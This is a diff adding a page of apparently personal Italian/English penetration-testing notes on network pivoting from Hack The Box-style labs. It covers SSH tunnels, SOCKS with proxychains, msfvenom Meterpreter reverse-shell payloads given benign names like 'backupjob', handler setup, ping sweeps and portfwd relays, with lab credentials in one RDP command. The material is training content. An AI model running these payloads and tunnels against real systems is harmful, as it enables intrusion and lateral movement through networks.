@@ -1,0 +1,305 @@
+﻿<!DOCTYPE html>
+<html lang="it">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Pivoting | Red Surface</title>
+  <meta name="description" content="Italian page" />
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Sora:wght@400;500;600;700;800&family=IBM+Plex+Mono:wght@400;500&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="styles.css" />
+</head><body data-page="research">
+  <div class="cursor-dot"></div>
+  <div class="cursor-blade"></div>
+  <div class="page-shell">
+    <header class="site-header">
+      <a class="brand" href="index.html">Red Surface</a>
+      <nav class="site-nav">
+        <a href="research.html" class="active">Research</a>
+        <a href="casefiles.html">Attack Paths</a>
+      </nav>
+    </header>
+    <main class="inner-page">
+      <section class="page-hero reveal">
+        <p class="eyebrow">Category</p>
+        <h1>Pivoting</h1>
+        <p class="lede">Italian page</p>
+      </section>
+            <section class="article-shell reveal category-intro-shell">
+        <article class="prose-card prose-card-wide">
+          <div class="prose"><h1>Pivoting</h1>
+<h2>SSH Tunneling</h2>
+<p>Il tunnel ssh ci permette di accadere a risorse remote che di solito noi non abbiamo accesso perch&#232; probabilmente sono interne ad una rete oppure permettono ad altri di accedere alle nostre risorse interne come un web server al quale esterni non hanno accesso.</p>
+<h2>Remote port forwarding</h2>
+<p><strong>Remote port forwarding</strong> allows you to take a reachable port from the SSH client (in this case, PC-1) and project it into a <strong>remote</strong> SSH server (the attacker&#39;s machine).</p>
+<p>&lt;figure&gt;&lt;img src=&quot;/files/Fklq2lMus4UYdRTDCNqr&quot; alt=&quot;&quot;&gt;&lt;figcaption&gt;&lt;/figcaption&gt;&lt;/figure&gt;</p>
+<p>In questo caso siccome abbiamo creato un tunnel ssh anche se non possiamo raggiungere direttamente il server sulla porta 3389, sfruttando il protocollo riusciamo a connetterci in quanto &#232; come se la connessione avvenisse direttamente da PC-1</p>
+<h2>Local port forwarding</h2>
+<p>Questa tecnica ci permette di accedere a risorse remote alle quali noi non abbiamo accesso.</p>
+<p>{% hint style=&quot;info&quot; %} Esempio, siamo atterrati su una macchina che ha il servizio RDP attivo, ma c&#39;&#232; un firewall che blocca la connessione verso il nostro host, ma abbiamo ssh aperto e quindi noi riusciamo a dirigere il traffico rdp verso ssh. {% endhint %}</p>
+<pre class="prose-code"><code class="language-bash">Executing the Local Port Forward
+Dynamic Port Forwarding with SSH and SOCKS Tunneling
+
+Zaccaria@htb[/htb]$ ssh -L 1234:localhost:3306 ubuntu@10.129.202.64
+
+ubuntu@10.129.202.64&#39;s password: 
+Welcome to Ubuntu 20.04.3 LTS (GNU/Linux 5.4.0-91-generic x86_64)
+
+ * Documentation:  https://help.ubuntu.com
+ * Management:     https://landscape.canonical.com
+ * Support:        https://ubuntu.com/advantage
+
+  System information as of Thu 24 Feb 2022 05:23:20 PM UTC
+
+  System load:             0.0
+  Usage of /:              28.4% of 13.72GB
+  Memory usage:            34%
+  Swap usage:              0%
+  Processes:               175
+  Users logged in:         1
+  IPv4 address for ens192: 10.129.202.64
+  IPv6 address for ens192: dead:beef::250:56ff:feb9:52eb
+  IPv4 address for ens224: 172.16.5.129
+
+ * Super-optimized for small spaces - read how we shrank the memory
+   footprint of MicroK8s to make it the smallest full K8s around.
+
+   https://ubuntu.com/blog/microk8s-memory-optimisation
+
+66 updates can be applied immediately.
+45 of these updates are standard security updates.
+To see these additional updates run: apt list --upgradable
+
+The -L command tells the SSH client to request the SSH server to forward all the data we send via the port 1234 to localhost:3306 on the Ubuntu server. By doing this, we should be able to access the MySQL service locally on port 1234. We can use Netstat or Nmap to query our local host on 1234 port to verify whether the MySQL service was forwarded.</code></pre>
+<pre class="prose-code"><code>ssh -L 8000:172.16.0.10:80 user@172.16.0.5 -fN</code></pre>
+<p>Con questo comando andiamo a fare un port forwarding locale dalla nostra porta 8000 alle 80 del nostro server target, &#232; importante usare una porta alta in quanto non &#232; occupata ne ha bisogno di privilegi sudo.</p>
+<p>Il parametro -fN serve per avere la nsotra shell indietro, mentre -N dice di non eseguire nessun comando.</p>
+<p><strong>Forwarding Multiple Ports</strong></p>
+<pre class="prose-code"><code class="language-bash">Zaccaria@htb[/htb]$ ssh -L 1234:localhost:3306 -L 8080:localhost:80 ubuntu@10.129.202.64</code></pre>
+<h2>SSH and SOCKS</h2>
+<p>SOCKS stands for <code>Socket Secure</code>, a protocol that helps communicate with servers where you have firewall restrictions in place. Unlike most cases where you would initiate a connection to connect to a service, in the case of SOCKS, the initial traffic is generated by a SOCKS client, which connects to the SOCKS server controlled by the user who wants to access a service on the client-side. Once the connection is established, network traffic can be routed through the SOCKS server on behalf of the connected client.</p>
+<p><strong>Enabling Dynamic Port Forwarding with SSH</strong></p>
+<pre class="prose-code"><code class="language-bash">Zaccaria@htb[/htb]$ ssh -D 9050 ubuntu@10.129.202.64</code></pre>
+<p><strong>Using Nmap with Proxychains</strong></p>
+<pre class="prose-code"><code>Zaccaria@htb[/htb]$ proxychains nmap -v -Pn -sT 172.16.5.19
+
+ProxyChains-3.1 (http://proxychains.sf.net)
+Host discovery disabled (-Pn). All addresses will be marked &#39;up&#39; and scan times may be slower.
+Starting Nmap 7.92 ( https://nmap.org ) at 2022-02-24 12:33 EST
+Initiating Parallel DNS resolution of 1 host. at 12:33
+Completed Parallel DNS resolution of 1 host. at 12:33, 0.15s elapsed
+Initiating Connect Scan at 12:33
+Scanning 172.16.5.19 [1000 ports]
+|S-chain|-&lt;&gt;-127.0.0.1:9050-&lt;&gt;&lt;&gt;-172.16.5.19:1720-&lt;--timeout
+|S-chain|-&lt;&gt;-127.0.0.1:9050-&lt;&gt;&lt;&gt;-172.16.5.19-&lt;--timeout
+|S-chain|-&lt;&gt;-127.0.0.1:9050-&lt;&gt;&lt;&gt;-172.16.5.19:587-&lt;--timeout
+|S-chain|-&lt;&gt;-127.0.0.1:9050-&lt;&gt;&lt;&gt;-172.16.5.19:445-&lt;&gt;&lt;&gt;-OK
+Discovered open port 445/tcp on 172.16.5.19
+|S-chain|-&lt;&gt;-127.0.0.1:9050-&lt;&gt;&lt;&gt;-172.16.5.19:8080-&lt;--timeout
+|S-chain|-&lt;&gt;-127.0.0.1:9050-&lt;&gt;&lt;&gt;-172.16.5.19:23-&lt;--timeout
+|S-chain|-&lt;&gt;-127.0.0.1:9050-&lt;&gt;&lt;&gt;-172.16.5.19:135-&lt;&gt;&lt;&gt;-OK
+Discovered open port 135/tcp on 172.16.5.19
+|S-chain|-&lt;&gt;-127.0.0.1:9050-&lt;&gt;&lt;&gt;-172.16.5.19:110-&lt;--timeout
+|S-chain|-&lt;&gt;-127.0.0.1:9050-&lt;&gt;&lt;&gt;-172.16.5.19:21-&lt;--timeout
+|S-chain|-&lt;&gt;-127.0.0.1:9050-&lt;&gt;&lt;&gt;-172.16.5.19:554-&lt;--timeout
+|S-chain|-&lt;&gt;-127.0.0.1:9050-&lt;&gt;&lt;&gt;-1172.16.5.19:25-&lt;--timeout
+|S-chain|-&lt;&gt;-127.0.0.1:9050-&lt;&gt;&lt;&gt;-172.16.5.19:5900-&lt;--timeout
+|S-chain|-&lt;&gt;-127.0.0.1:9050-&lt;&gt;&lt;&gt;-172.16.5.19:1025-&lt;--timeout
+|S-chain|-&lt;&gt;-127.0.0.1:9050-&lt;&gt;&lt;&gt;-172.16.5.19:143-&lt;--timeout
+|S-chain|-&lt;&gt;-127.0.0.1:9050-&lt;&gt;&lt;&gt;-172.16.5.19:199-&lt;--timeout
+|S-chain|-&lt;&gt;-127.0.0.1:9050-&lt;&gt;&lt;&gt;-172.16.5.19:993-&lt;--timeout
+|S-chain|-&lt;&gt;-127.0.0.1:9050-&lt;&gt;&lt;&gt;-172.16.5.19:995-&lt;--timeout
+|S-chain|-&lt;&gt;-127.0.0.1:9050-&lt;&gt;&lt;&gt;-172.16.5.19:3389-&lt;&gt;&lt;&gt;-OK
+Discovered open port 3389/tcp on 172.16.5.19
+|S-chain|-&lt;&gt;-127.0.0.1:9050-&lt;&gt;&lt;&gt;-172.16.5.19:443-&lt;--timeout
+|S-chain|-&lt;&gt;-127.0.0.1:9050-&lt;&gt;&lt;&gt;-172.16.5.19:80-&lt;--timeout
+|S-chain|-&lt;&gt;-127.0.0.1:9050-&lt;&gt;&lt;&gt;-172.16.5.19:113-&lt;--timeout
+|S-chain|-&lt;&gt;-127.0.0.1:9050-&lt;&gt;&lt;&gt;-172.16.5.19:8888-&lt;--timeout
+|S-chain|-&lt;&gt;-127.0.0.1:9050-&lt;&gt;&lt;&gt;-172.16.5.19:139-&lt;&gt;&lt;&gt;-OK
+Discovered open port 139/tcp on 172.16.5.19</code></pre>
+<p>Now all the traffic will be delivered from nmap to 9050 and the final server.</p>
+<p>Now the connection will be send over ssh connection.</p>
+<h2>Meterpreter Tunneling &amp; Port Forwarding</h2>
+<p><strong>Creating Payload for Ubuntu Pivot Host</strong></p>
+<pre class="prose-code"><code class="language-bash">Zaccaria@htb[/htb]$ msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=10.10.14.18 -f elf -o backupjob LPORT=8080
+
+[-] No platform was selected, choosing Msf::Module::Platform::Linux from the payload
+[-] No arch selected, selecting arch: x64 from the payload
+No encoder specified, outputting raw payload
+Payload size: 130 bytes
+Final size of elf file: 250 bytes
+Saved as: backupjob</code></pre>
+<p>{% hint style=&quot;info&quot; %} If we have compromised an ubuntu pivoting machine, we can craft this payload with msfvenom in order to receive a reverse shell back to our machine, in the next paragraph we are going to see how to set up the handler. {% endhint %}</p>
+<pre class="prose-code"><code class="language-bash">msf6 &gt; use exploit/multi/handler
+
+[*] Using configured payload generic/shell_reverse_tcp
+msf6 exploit(multi/handler) &gt; set lhost 0.0.0.0
+lhost =&gt; 0.0.0.0
+msf6 exploit(multi/handler) &gt; set lport 8080
+lport =&gt; 8080
+msf6 exploit(multi/handler) &gt; set payload linux/x64/meterpreter/reverse_tcp
+payload =&gt; linux/x64/meterpreter/reverse_tcp
+msf6 exploit(multi/handler) &gt; run
+[*] Started reverse TCP handler on 0.0.0.0:8080 </code></pre>
+<p>{% hint style=&quot;info&quot; %} We should use the same payload used for the msfvenom malicious code.</p>
+<p>The lhost should be 0.0.0.0 because it says &quot;accept all incoming connection from all the nics on port 8080&quot;. {% endhint %}</p>
+<p>Italiano: L&#39;handler ascolter&#224; su tutte le interfacce presenti sulla nostra macchina.</p>
+<p>Once we &#39;ll execute the payload inside the pivot host, the reverse shell will be available to our machine.</p>
+<p><strong>Meterpreter Session Establishment</strong></p>
+<pre class="prose-code"><code class="language-shell-session">[*] Sending stage (3020772 bytes) to 10.129.202.64
+[*] Meterpreter session 1 opened (10.10.14.18:8080 -&gt; 10.129.202.64:39826 ) at 2022-03-03 12:27:43 -0500
+meterpreter &gt; pwd
+
+/home/ubuntu</code></pre>
+<h2>Ping Sweep</h2>
+<pre class="prose-code"><code class="language-bash">for i in {1..254} ;do (ping -c 1 172.16.5.$i | grep &quot;bytes from&quot; &amp;) ;done</code></pre>
+<p><strong>Ping Sweep For Loop Using CMD</strong></p>
+<pre class="prose-code"><code class="language-sh">for /L %i in (1 1 254) do ping 172.16.5.%i -n 1 -w 100 | find &quot;Reply&quot;</code></pre>
+<p><strong>Ping Sweep Using PowerShell</strong></p>
+<pre class="prose-code"><code class="language-powershell">1..254 | % {&quot;172.16.5.$($_): $(Test-Connection -count 1 -comp 172.15.5.$($_) -quiet)&quot;}</code></pre>
+<pre class="prose-code"><code class="language-shell-session">meterpreter &gt; run post/multi/gather/ping_sweep RHOSTS=172.16.5.0/23
+
+[*] Performing ping sweep for IP range 172.16.5.0/23</code></pre>
+<h3>Port Forwarding</h3>
+<p>Port forwarding can also be accomplished using Meterpreter&#39;s <code>portfwd</code> module. We can enable a listener on our attack host and request Meterpreter to forward all the packets received on this port via our Meterpreter session to a remote host on the 172.16.5.0/23 network.</p>
+<p><strong>Portfwd options</strong></p>
+<p>Meterpreter Tunneling &amp; Port Forwarding</p>
+<pre class="prose-code"><code class="language-bash">meterpreter &gt; help portfwd
+
+Usage: portfwd [-h] [add | delete | list | flush] [args]
+
+
+OPTIONS:
+
+    -h        Help banner.
+    -i &lt;opt&gt;  Index of the port forward entry to interact with (see the &quot;list&quot; command).
+    -l &lt;opt&gt;  Forward: local port to listen on. Reverse: local port to connect to.
+    -L &lt;opt&gt;  Forward: local host to listen on (optional). Reverse: local host to connect to.
+    -p &lt;opt&gt;  Forward: remote port to connect to. Reverse: remote port to listen on.
+    -r &lt;opt&gt;  Forward: remote host to connect to.
+    -R        Indicates a reverse port forward.</code></pre>
+<p><strong>Creating Local TCP Relay</strong></p>
+<p>Meterpreter Tunneling &amp; Port Forwarding</p>
+<pre class="prose-code"><code class="language-bash">meterpreter &gt; portfwd add -l 3300 -p 3389 -r 172.16.5.19
+
+[*] Local TCP relay created: :3300 &lt;-&gt; 172.16.5.19:3389</code></pre>
+<p>The above command requests the Meterpreter session to start a listener on our attack host&#39;s local port (<code>-l</code>) <code>3300</code> and forward all the packets to the remote (<code>-r</code>) Windows server <code>172.16.5.19</code> on <code>3389</code> port (<code>-p</code>) via our Meterpreter session. Now, if we execute xfreerdp on our localhost:3300, we will be able to create a remote desktop session.</p>
+<p><strong>Connecting to Windows Target through localhost</strong></p>
+<p>Meterpreter Tunneling &amp; Port Forwarding</p>
+<pre class="prose-code"><code class="language-bash">Zaccaria@htb[/htb]$ xfreerdp /v:localhost:3300 /u:victor /p:pass@123</code></pre>
+<h3>Meterpreter Reverse Port Forwarding</h3>
+<p>Similar to local port forwards, Metasploit can also perform <code>reverse port forwarding</code> with the below command, where you might want to listen on a specific port on the compromised server and forward all incoming shells from the Ubuntu server to our attack host. We will start a listener on a new port on our attack host for Windows and request the Ubuntu server to forward all requests received to the Ubuntu server on port <code>1234</code> to our listener on port <code>8081</code>.</p>
+<p>We can create a reverse port forward on our existing shell from the previous scenario using the below command. This command forwards all connections on port <code>1234</code> running on the Ubuntu server to our attack host on local port (<code>-l</code>) <code>8081</code>. We will also configure our listener to listen on port 8081 for a Windows shell.</p>
+<p><strong>Reverse Port Forwarding Rules</strong></p>
+<p>Meterpreter Tunneling &amp; Port Forwarding</p>
+<pre class="prose-code"><code class="language-bash">meterpreter &gt; portfwd add -R -l 8081 -p 1234 -L 10.10.14.18
+
+[*] Local TCP relay created: 10.10.14.18:8081 &lt;-&gt; :1234</code></pre>
+<p><strong>In questo caso sulla macchina compromessa (server ubuntu) apriamo la porta 1234 e tutte le connessioni che hanno quella porta di riferimento verranno inviate sulla porta 8081 della nostra macchina locale.</strong></p>
+<p><strong>Configuring &amp; Starting multi/handler</strong></p>
+<p>Meterpreter Tunneling &amp; Port Forwarding</p>
+<pre class="prose-code"><code class="language-bash">meterpreter &gt; bg
+
+[*] Backgrounding session 1...
+msf6 exploit(multi/handler) &gt; set payload windows/x64/meterpreter/reverse_tcp
+payload =&gt; windows/x64/meterpreter/reverse_tcp
+msf6 exploit(multi/handler) &gt; set LPORT 8081 
+LPORT =&gt; 8081
+msf6 exploit(multi/handler) &gt; set LHOST 0.0.0.0 
+LHOST =&gt; 0.0.0.0
+msf6 exploit(multi/handler) &gt; run
+
+[*] Started reverse TCP handler on 0.0.0.0:8081 </code></pre>
+<p>We can now create a reverse shell payload that will send a connection back to our Ubuntu server on <code>172.16.5.129</code>:<code>1234</code> when executed on our Windows host. Once our Ubuntu server receives this connection, it will forward that to <code>attack host&#39;s ip</code>:<code>8081</code> that we configured.</p>
+<p><strong>Generating the Windows Payload</strong></p>
+<p>Meterpreter Tunneling &amp; Port Forwarding</p>
+<pre class="prose-code"><code class="language-bash">Zaccaria@htb[/htb]$ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=172.16.5.129 -f exe -o backupscript.exe LPORT=1234
+
+[-] No platform was selected, choosing Msf::Module::Platform::Windows from the payload
+[-] No arch selected, selecting arch: x64 from the payload
+No encoder specified, outputting raw payload
+Payload size: 510 bytes
+Final size of exe file: 7168 bytes
+Saved as: backupscript.exe</code></pre>
+<p>Finally, if we execute our payload on the Windows host, we should be able to receive a shell from Windows pivoted via the Ubuntu server.</p>
+<p><strong>Establishing the Meterpreter session</strong></p>
+<p>Meterpreter Tunneling &amp; Port Forwarding</p>
+<pre class="prose-code"><code class="language-bash">[*] Started reverse TCP handler on 0.0.0.0:8081 
+[*] Sending stage (200262 bytes) to 10.10.14.18
+[*] Meterpreter session 2 opened (10.10.14.18:8081 -&gt; 10.10.14.18:40173 ) at 2022-03-04 15:26:14 -0500
+
+meterpreter &gt; shell
+Process 2336 created.
+Channel 1 created.
+Microsoft Windows [Version 10.0.17763.1637]
+(c) 2018 Microsoft Corporation. All rights reserved.
+
+C:\&gt;</code></pre></div>
+        </article>
+      </section>
+      <section class="split-panel reveal">
+        <div>
+          <p class="section-kicker">Collection</p>
+          <h2>6 articoli raccolti in una singola traccia tecnica.</h2>
+        </div>
+        <div class="highlight-list-block">
+          <p class="section-kicker">Ultimi aggiornati</p>
+          <ul class="highlight-list"><li><a href="articles/pivoting-pivoting-with-rdp.html">Pivoting with RDP</a><span>05 mar 2025</span></li><li><a href="articles/pivoting-pivoting-chisel.html">Pivoting Chisel</a><span>28 feb 2025</span></li><li><a href="articles/pivoting-icmp-tunneling.html">Icmp Tunneling</a><span>28 feb 2025</span></li></ul>
+        </div>
+      </section>
+      <section class="article-grid">
+        <article class="article-card reveal">
+  <div class="article-meta"><span>Pivoting</span><span>05 mar 2025</span></div>
+  <h3>Pivoting with RDP</h3>
+  <p>Articolo della raccolta Pivoting.</p>
+  <div class="card-actions compact">
+    <a class="button secondary magnetic" href="articles/pivoting-pivoting-with-rdp.html">Apri articolo</a>
+  </div>
+</article>
+<article class="article-card reveal">
+  <div class="article-meta"><span>Pivoting</span><span>28 feb 2025</span></div>
+  <h3>Pivoting Chisel</h3>
+  <p>Articolo della raccolta Pivoting.</p>
+  <div class="card-actions compact">
+    <a class="button secondary magnetic" href="articles/pivoting-pivoting-chisel.html">Apri articolo</a>
+  </div>
+</article>
+<article class="article-card reveal">
+  <div class="article-meta"><span>Pivoting</span><span>28 feb 2025</span></div>
+  <h3>Icmp Tunneling</h3>
+  <p>Articolo della raccolta Pivoting.</p>
+  <div class="card-actions compact">
+    <a class="button secondary magnetic" href="articles/pivoting-icmp-tunneling.html">Apri articolo</a>
+  </div>
+</article>
+<article class="article-card reveal">
+  <div class="article-meta"><span>Pivoting</span><span>25 feb 2025</span></div>
+  <h3>DNS Tunneling</h3>
+  <p>Articolo della raccolta Pivoting.</p>
+  <div class="card-actions compact">
+    <a class="button secondary magnetic" href="articles/pivoting-dns-tunneling.html">Apri articolo</a>
+  </div>
+</article>
+<article class="article-card reveal">
+  <div class="article-meta"><span>Pivoting</span><span>24 feb 2025</span></div>
+  <h3>Pivoting with other tools</h3>
+  <p>Plink, short for PuTTY Link, is a Windows command-line SSH tool that comes as a part of the PuTTY package when installed. Similar to SSH, Plink can also be used to create dynamic port forwards and SOC</p>
+  <div class="card-actions compact">
+    <a class="button secondary magnetic" href="articles/pivoting-pivoting-with-other-tools.html">Apri articolo</a>
+  </div>
+</article>
+<article class="article-card reveal">
+  <div class="article-meta"><span>Pivoting</span><span>18 feb 2025</span></div>
+  <h3>Pivoting with Socat</h3>
+  <p>Socat is a bidirectional relay tool that can create pipe sockets between 2 independent network channels without needing to use SSH tunneling. It acts as a redirector that can listen on one host and po</p>
+  <div class="card-actions compact">
+    <a class="button secondary magnetic" href="articles/pivoting-pivoting-with-socat.html">Apri articolo</a>
+  </div>
+</article>
+      </section>
+    </main>
+  </div>
+  <script src="script.js"></script>
+</body>
+</html>
